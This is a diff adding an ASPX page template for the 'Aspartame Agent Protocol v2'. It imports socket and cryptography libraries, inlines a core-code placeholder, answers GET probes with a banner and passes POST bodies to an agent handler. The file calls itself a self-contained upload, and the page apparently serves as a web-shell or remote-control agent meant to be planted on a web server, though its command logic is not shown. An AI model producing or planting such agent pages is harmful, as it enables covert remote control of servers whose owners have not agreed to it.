@@ -1,0 +1,33 @@
+<%@ Page Language="C#" %>
+<%@ Import Namespace="System" %>
+<%@ Import Namespace="System.IO" %>
+<%@ Import Namespace="System.Text" %>
+<%@ Import Namespace="System.Net" %>
+<%@ Import Namespace="System.Net.Sockets" %>
+<%@ Import Namespace="System.Security.Cryptography" %>
+<%@ Import Namespace="System.Collections.Generic" %>
+<%@ Import Namespace="System.Threading" %>
+<%@ Import Namespace="System.Web" %>
+<script runat="server">
+/*
+ * Aspartame Agent Protocol v2 (AAP/2) -- ASPX backend.
+ * See dotnet-core.cs.tmpl for the protocol and design notes; that file is
+ * inlined verbatim below so this page is a single self-contained upload.
+ */
+{{DOTNET_CORE}}
+
+protected void Page_Load(object sender, EventArgs e)
+{
+    // A GET with no body is the cheapest liveness probe; answering it here
+    // keeps an accidental browser visit from looking like a protocol error.
+    if (Request.RequestType == "GET" && Request.ContentLength <= 0)
+    {
+        Response.ContentType = "text/plain";
+        Response.Write("aspartame agent");
+        return;
+    }
+    string outp = Aap.Handle(Context, "aspx");
+    Response.ContentType = "application/octet-stream";
+    Response.Write(outp);
+}
+</script>
